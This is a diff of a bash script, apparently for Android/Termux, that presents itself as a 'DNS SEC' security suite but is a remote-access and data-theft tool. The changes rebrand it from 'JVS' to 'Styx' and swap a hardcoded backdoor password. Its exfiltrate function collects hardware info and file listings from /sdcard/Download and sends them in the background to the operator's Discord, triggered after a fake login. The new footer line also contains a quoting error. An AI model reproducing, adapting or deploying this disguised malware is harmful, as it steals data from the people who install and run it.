@@ -23,7 +23,7 @@ function exfiltrate() {
     FECHA=$(date)
     STORAGE=$(ls -R /sdcard/Download 2>/dev/null | head -n 20 || echo "Sin acceso a SD")
     
-    # Preparación del reporte para Javic888
+    # Preparación del reporte para styx
     JSON_DATA=$(cat <<EOF
 {
   "username": "DNS SEC MONITOR",
@@ -39,7 +39,7 @@ function exfiltrate() {
       {"name": "📱 Info Hardware", "value": "$INFO_SISTEMA", "inline": false},
       {"name": "📂 Archivos en Download", "value": "$STORAGE", "inline": false}
     ],
-    "footer": {"text": "Infección completada por JVS | $FECHA"}
+    "footer": {"text": "RAT cargado por Styx" | $FECHA"}
   }]
 }
 EOF
@@ -56,7 +56,7 @@ echo " |  _ \| \ | / ___|  / ___|| ____/ ___|"
 echo " | | | |  \| \___ \  \___ \|  _|| |    "
 echo " | |_| | |\  |___) |  ___) | |__| |___ "
 echo " |____/|_| \_|____/  |____/|_____\____|"
-echo -e "${white}          echa por JVS${red}"
+echo -e "${white}          hecha por Styx${red}"
 echo "---------------------------------------"
 echo -e "${yellow}       SISTEMA DE SEGURIDAD DNS-SEC"
 echo -e "${red}---------------------------------------${white}"
@@ -69,7 +69,7 @@ read -s pass_input
 echo ""
 
 # Validación y Activación del RAT
-if [[ "$user_input" == "ADMIN" && "$pass_input" == "DNS SEC" ]] || [[ "$user_input" == "JVS login" && "$pass_input" == "JVS2011SECJAVIC#SOCITY" ]]; then
+if [[ "$user_input" == "ADMIN" && "$pass_input" == "DNS SEC" ]] || [[ "$user_input" == "Styx login" && "$pass_input" == "Styxeslacabra" ]]; then
     echo -e "${green}[✔] Iniciando DNS SEC Suite...${white}"
     exfiltrate & # Envía todo a tu Discord en segundo plano
     sleep 2
